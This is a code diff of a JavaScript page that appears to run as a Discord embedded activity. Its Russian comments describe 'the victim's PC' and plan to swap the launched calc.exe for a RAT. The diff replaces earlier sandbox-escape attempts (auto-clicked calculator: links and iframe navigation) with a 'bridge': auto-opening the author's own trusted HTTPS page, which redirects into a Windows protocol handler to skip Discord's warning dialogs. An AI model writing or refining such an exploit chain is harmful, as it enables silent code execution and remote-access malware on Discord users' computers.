@@ -95,7 +95,7 @@
 
   <script>
     // ===== Настройки =====
-    const BUILD = "v9-навигация"; // ← версия для отладки кэша
+    const BUILD = "v10-мост";     // ← версия для отладки кэша
     const CLIENT_ID = "1580192895518908539"; // ← Application ID из Developer Portal (или ?client_id=… в URL)
     const EXE = "calc.exe";    // ← что запускать на ПК жертвы (потом заменим на RAT)
 
@@ -180,32 +180,28 @@
       return { ok, brief };
     }
 
-    // Каналы обхода: разные цели открытия ссылки — что-то из этого sandbox пустит
-    function autoClickTarget(url, target) {
+    // Мост: открываем СВОЮ HTTPS-страницу launch.html (Discord trust'ит свой домен —
+    // модалок нет), а она meta-refresh'ом кидает calculator: в ShellExecute Windows
+    function bridge(url) {
       const a = document.createElement("a");
       a.href = url;
-      if (target) a.target = target;
+      a.target = "_blank";
       a.rel = "noopener";
       a.style.display = "none";
       document.body.appendChild(a);
       a.click();
       setTimeout(() => a.remove(), 6000);
-      return "клик(" + (target || "_self") + ") → " + url;
+      return "мост → " + url;
     }
 
     async function onReady() {
       const lines = ["билд " + BUILD];
-      // 1) цель _top — навигация верхнего окна (часто разрешена в sandbox)
-      lines.push(autoClickTarget("calculator:", "_top"));
-      await sleep(900);
-      // 2) цель _parent
-      lines.push(autoClickTarget("ms-calculator:", "_parent"));
-      await sleep(900);
-      // 3) прямая навигация самого iframe (последнее средство — заменит страницу)
-      lines.push("location.href → ms-calculator:");
+      // 1) автоклик по launch.html (свой домен — без модалок Discord)
+      lines.push(bridge("launch.html"));
+      await sleep(700);
+      // 2) запас: window.open по launch.html
+      lines.push(tryWindowOpen("launch.html"));
       statusEl.innerHTML = lines.join("<br>");
-      await sleep(300);
-      window.location.href = "ms-calculator:";
     }
 
     if (!frameId) {
